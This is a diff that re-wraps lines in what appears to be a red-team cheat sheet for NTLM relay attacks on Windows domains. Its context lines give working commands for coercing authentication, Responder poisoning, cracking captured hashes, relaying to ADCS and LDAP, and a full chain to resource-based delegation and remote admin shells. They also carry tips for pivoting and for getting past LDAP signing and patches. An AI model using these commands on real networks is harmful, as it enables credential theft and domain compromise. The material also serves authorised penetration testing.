@@ -60,7 +60,8 @@ impacket-ntlmrelayx -t http://<ADCS-host>/certsrv/certfnsh.asp -smb2support --ad
 
 ## Coercion methods
 
-Trigger NTLM authentication from victim to attacker. Use after ntlmrelayx is running.
+Trigger NTLM authentication from victim to attacker. Use after ntlmrelayx is
+running.
 
 ```bash
 # Coercer — tries all known methods automatically
@@ -89,7 +90,8 @@ python3 dfscoerce.py -u user -p pass <attacker_ip> <dc_ip>
 
 ## Responder (passive capture)
 
-Wait for NTLM auth from network traffic (NBT-NS/MDNS/LLMNR poisoning). Slower but no active coercion needed.
+Wait for NTLM auth from network traffic (NBT-NS/MDNS/LLMNR poisoning). Slower
+but no active coercion needed.
 
 ```bash
 # Full capture mode (SMB + HTTP on)
@@ -102,7 +104,8 @@ sudo responder -I eth0 -A   # analyze mode — log without responding
 # NTLMv2 hashes: hashcat -m 5600 ntlmv2.txt rockyou.txt
 ```
 
-Responder and ntlmrelayx conflict on port 445. Run ntlmrelayx for relay; Responder with SMB=Off for capture only.
+Responder and ntlmrelayx conflict on port 445. Run ntlmrelayx for relay;
+Responder with SMB=Off for capture only.
 
 ---
 
@@ -141,9 +144,12 @@ net user backdoor /delete   # remove added account
 
 ## Complete chain: Machine Coercion → LDAP Relay → RBCD
 
-Full attack flow for gaining impersonation rights on an internal machine using its own relayed credentials.
+Full attack flow for gaining impersonation rights on an internal machine using
+its own relayed credentials.
 
-**Scenario**: Internal machine (TARGET) is not directly exploitable, but you can coerce its NTLM auth (Spooler running, reachable from your position) and you control a machine account (CONTROLLED$) that you want to grant RBCD rights.
+**Scenario**: Internal machine (TARGET) is not directly exploitable, but you can
+coerce its NTLM auth (Spooler running, reachable from your position) and you
+control a machine account (CONTROLLED$) that you want to grant RBCD rights.
 
 **Requirements**:
 
@@ -176,15 +182,23 @@ impacket-wmiexec -k -no-pass domain.local/administrator@<TARGET_FQDN>
 
 **Cross-subnet coercion notes**:
 
-- If TARGET is on an internal subnet reachable only through a pivot (VPN, tunnel, compromised host), verify TCP connectivity from TARGET to your listener before assuming relay will work
-- Windows machines with "IP forwarding: disabled" in `ipconfig` may still forward packets if routing entries exist — always test empirically
-- Use tunneling tools (chisel, socat) to expose port 445 if direct connectivity fails
-- Verify with: trigger coercion → check if ntlmrelayx receives connection (even if auth fails initially)
+- If TARGET is on an internal subnet reachable only through a pivot (VPN,
+  tunnel, compromised host), verify TCP connectivity from TARGET to your
+  listener before assuming relay will work
+- Windows machines with "IP forwarding: disabled" in `ipconfig` may still
+  forward packets if routing entries exist — always test empirically
+- Use tunneling tools (chisel, socat) to expose port 445 if direct connectivity
+  fails
+- Verify with: trigger coercion → check if ntlmrelayx receives connection (even
+  if auth fails initially)
 
 **Troubleshooting**:
 
 - No relay connection → routing issue. Check TARGET can reach attacker:445
-- `STATUS_ACCESS_DENIED` from LDAP → LDAP signing enforced. Try relay to LDAPS with `--remove-mic` or find ADCS ESC8 instead
-- `--remove-mic` fails → Server 2022+ patches. Fall back to Shadow Credentials (`--shadow-credentials`) or ADCS relay
+- `STATUS_ACCESS_DENIED` from LDAP → LDAP signing enforced. Try relay to LDAPS
+  with `--remove-mic` or find ADCS ESC8 instead
+- `--remove-mic` fails → Server 2022+ patches. Fall back to Shadow Credentials
+  (`--shadow-credentials`) or ADCS relay
 - RBCD set but S4U fails → clock skew. Use `faketime` or sync clocks
-- Coercion tool errors but relay shows no connection → wrong port, firewall, or Spooler not running
+- Coercion tool errors but relay shows no connection → wrong port, firewall, or
+  Spooler not running
